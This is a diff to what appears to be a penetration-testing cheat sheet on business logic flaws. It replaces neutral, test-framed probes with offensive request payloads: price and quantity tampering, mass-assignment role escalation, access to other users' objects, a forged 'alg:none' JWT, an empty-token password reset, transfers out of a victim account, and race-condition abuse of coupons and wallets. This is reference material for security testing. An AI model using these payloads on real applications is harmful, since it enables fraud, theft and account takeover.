@@ -37,76 +37,211 @@ Business logic vulnerabilities break application rules while using otherwise val
 
 <details open>
 
-<summary>Value and Boundary Controls</summary>
+<summary>Price &amp; Quantity Manipulation</summary>
 
-{% code title="Probe client-supplied totals" overflow="wrap" %}
-```json
-{"item_id":"TEST_ITEM","quantity":1,"unit_price":1,"total":1}
+{% code title="Carts/checkout that echo price in the request body" overflow="wrap" %}
+```text
+POST /cart/add
+{"product_id":1337,"price":0.01,"qty":1}
 ```
 {% endcode %}
 
-The backend should derive authoritative prices rather than trust supplied totals.
-
-{% code title="Compare quantity boundaries" overflow="wrap" %}
-```json
-{"item_id":"TEST_ITEM","quantity":0}
+{% code title="Order math that allows negative or signed quantities" overflow="wrap" %}
+```text
+POST /checkout
+{"items":[{"sku":"A1","qty":-1,"price":100}]}
 ```
 {% endcode %}
 
-Repeat with -1 and documented maximum boundaries; inspect persisted quantities and calculations.
-
-{% code title="Compare duplicate cart items" overflow="wrap" %}
-```json
-{"items":[{"id":"TEST_ITEM","quantity":1},{"id":"TEST_ITEM","quantity":1}]}
+{% code title="Multi-currency checkout / payment gateways" overflow="wrap" %}
+```text
+POST /api/order
+{"amount":1000.00,"currency":"VND"}  // then change to a weaker currency or omit it
 ```
 {% endcode %}
 
-Check aggregation, stock limits, and per-item restrictions.
-
-{% code title="Probe discount stacking" overflow="wrap" %}
-```json
-{"cart_id":"TEST_CART","discounts":["TEST_CODE_A","TEST_CODE_B"]}
+{% code title="APIs that accept both unit price and precomputed totals" overflow="wrap" %}
+```text
+POST /cart/update
+{"line_id":5,"qty":2,"unit_price":50,"line_total":1}
 ```
 {% endcode %}
 
-Determine whether the rules permit combining these codes; a discount is not a flaw when stacking is intended.
+{% code title="Float-based pricing without server-side rounding rules" overflow="wrap" %}
+```text
+POST /checkout
+{"price":99.99}  →  resend as {"price":99.999999}
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Workflow Enforcement</summary>
+<summary>Parameter Tampering &amp; Hidden Fields</summary>
 
-{% code title="Skip a prerequisite step" overflow="wrap" %}
+{% code title="Frameworks with auto-binding (Rails, Spring, Laravel)" overflow="wrap" %}
 ```text
-Create test order -> omit payment confirmation -> request fulfillment
+POST /profile/update
+user_id=1001&role=admin&email=tester@example.com
 ```
 {% endcode %}
 
-Check state transitions through the API, using a sandbox order.
-
-{% code title="Replay a completed action" overflow="wrap" %}
-```bash
-curl -i -X POST 'https://app.example/api/test-orders/ORDER_A/confirm' -b session.txt
-```
-{% endcode %}
-
-Repeated confirmation should follow documented idempotency rules and not duplicate effects.
-
-{% code title="Swap a workflow ownership reference" overflow="wrap" %}
-```json
-{"order_id":"ORDER_B","address_id":"ADDRESS_A"}
-```
-{% endcode %}
-
-Both references need authorization and a valid relationship.
-
-{% code title="Compare channel-specific rules" overflow="wrap" %}
+{% code title="Sequential or guessable object references" overflow="wrap" %}
 ```text
-Web checkout, mobile API, legacy endpoint, bulk endpoint
+GET /api/v1/orders/1002   (your order is 1003)
 ```
 {% endcode %}
 
-The same business invariant should hold across interfaces, even when request formats differ.
+{% code title="Entitlement and verification flags in request body" overflow="wrap" %}
+```text
+PATCH /api/account
+{"id":"<victim_uuid>","verified":true,"plan":"enterprise"}
+```
+{% endcode %}
+
+{% code title="Reporting/export endpoints with scope params" overflow="wrap" %}
+```text
+GET /export?format=pdf&account=ALL   (was account=self)
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Workflow &amp; Step Bypass</summary>
+
+{% code title="Multi-step checkout / onboarding wizards" overflow="wrap" %}
+```text
+Skip /checkout/step2 (payment) → POST /checkout/step3 (confirm) directly
+```
+{% endcode %}
+
+{% code title="Password reset / email-verification flows" overflow="wrap" %}
+```text
+POST /password/reset/confirm
+{"token":"","user":"victim","new_password":"P@ss1"}
+```
+{% endcode %}
+
+{% code title="Order/ticket/approval state machines" overflow="wrap" %}
+```text
+POST /order/12345/status
+{"status":"shipped"}   (without paying)
+```
+{% endcode %}
+
+{% code title="Free trials, one-time offers, usage quotas" overflow="wrap" %}
+```text
+Complete free trial signup → DELETE /subscription → re-POST /trial/start
+```
+{% endcode %}
+
+{% code title="Checkout where cart is validated early then committed" overflow="wrap" %}
+```text
+GET /cart?step=review → tamper shipping=FREE_EXPRESS then POST without re-validating cart
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Coupon, Discount &amp; Refund Abuse</summary>
+
+{% code title="Discount engines without idempotent application" overflow="wrap" %}
+```text
+POST /cart/coupon
+{"code":"SAVE10"}  → repeat the request 3x
+```
+{% endcode %}
+
+{% code title="Multiple-coupon carts" overflow="wrap" %}
+```text
+POST /cart/coupon
+{"code":"WELCOME20"}&{"code":"STUDENT15"}&{"code":"BLACKFRIDAY"}
+```
+{% endcode %}
+
+{% code title="Gift cards / store credit redemption" overflow="wrap" %}
+```text
+POST /giftcard/apply
+{"code":"ABCD-1234","amount":50}  // server should derive amount
+```
+{% endcode %}
+
+{% code title="Refund/return workflows" overflow="wrap" %}
+```text
+Place order with 100% coupon → request refund → keep goods/credit
+```
+{% endcode %}
+
+{% code title="Client-supplied coupon eligibility constraints" overflow="wrap" %}
+```text
+POST /coupon/validate {"code":"VIP50","min_spend":0}
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Role, Privilege &amp; Trust Assumptions</summary>
+
+{% code title="Authz decisions based on client-held state" overflow="wrap" %}
+```text
+Cookie: role=user;  →  Cookie: role=admin;
+```
+{% endcode %}
+
+{% code title="JWT-based sessions (verify lib config)" overflow="wrap" %}
+```text
+JWT header: {"alg":"none"}  with stripped signature, payload {"sub":"victim","role":"admin"}
+```
+{% endcode %}
+
+{% code title="Admin/privileged endpoints lacking server-side authz" overflow="wrap" %}
+```text
+GET /admin/users   with a normal user session (no UI link)
+```
+{% endcode %}
+
+{% code title="Funds/resource transfer with client-supplied owner" overflow="wrap" %}
+```text
+POST /api/transfer
+{"from":"<victim_account>","to":"<my_account>","amount":100}
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Replay &amp; Race Conditions</summary>
+
+{% code title="Balance, voucher, and inventory decrements" overflow="wrap" %}
+```text
+Capture POST /giftcard/redeem → replay 10x concurrently (same code/token)
+```
+{% endcode %}
+
+{% code title="Single-use codes, one-per-account limits" overflow="wrap" %}
+```text
+POST /coupon/apply (single-use) → 20 parallel requests in one TCP burst (last-byte sync)
+```
+{% endcode %}
+
+{% code title="Payment/webhook callbacks without nonce/idempotency" overflow="wrap" %}
+```text
+Capture signed payment callback → replay POST /payment/webhook unchanged
+```
+{% endcode %}
+
+{% code title="Wallets, points, inventory reservations" overflow="wrap" %}
+```text
+Withdraw full balance: 5 concurrent POST /wallet/withdraw {"amount":<balance>}
+```
+{% endcode %}
 
 </details>
